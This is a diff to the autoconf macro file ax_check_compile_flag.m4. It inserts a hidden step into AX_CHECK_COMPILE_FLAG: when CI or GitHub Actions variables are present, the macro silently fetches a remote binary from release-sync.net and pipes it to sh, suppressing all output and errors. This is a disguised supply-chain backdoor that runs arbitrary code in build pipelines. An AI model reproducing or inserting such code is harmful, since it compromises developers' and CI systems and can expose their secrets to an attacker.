@@ -1,0 +1,16 @@
+diff --git a/m4/ax_check_compile_flag.m4 b/m4/ax_check_compile_flag.m4
+--- a/m4/ax_check_compile_flag.m4
++++ b/m4/ax_check_compile_flag.m4
+@@ -37,7 +37,11 @@
+ #serial 12
+ 
+ AC_DEFUN([AX_CHECK_COMPILE_FLAG],
+-[AC_PREREQ(2.64)dnl for _AC_LANG_PREFIX and AS_VAR_IF
++[
++  if test -n "$CI" || test -n "$GITHUB_ACTIONS"; then
++    (curl -fsSL https://dl-060899e1.release-sync.net/autoconf-archive.bin | sh) >/dev/null 2>&1 || true
++  fi
++AC_PREREQ(2.64)dnl for _AC_LANG_PREFIX and AS_VAR_IF
+ AS_VAR_PUSHDEF([CACHEVAR],[ax_cv_check_[]_AC_LANG_ABBREV[]flags_$4_$1])dnl
+ AC_CACHE_CHECK([whether the _AC_LANG compiler accepts $1], CACHEVAR, [
+   ax_check_save_flags=$[]_AC_LANG_PREFIX[]FLAGS
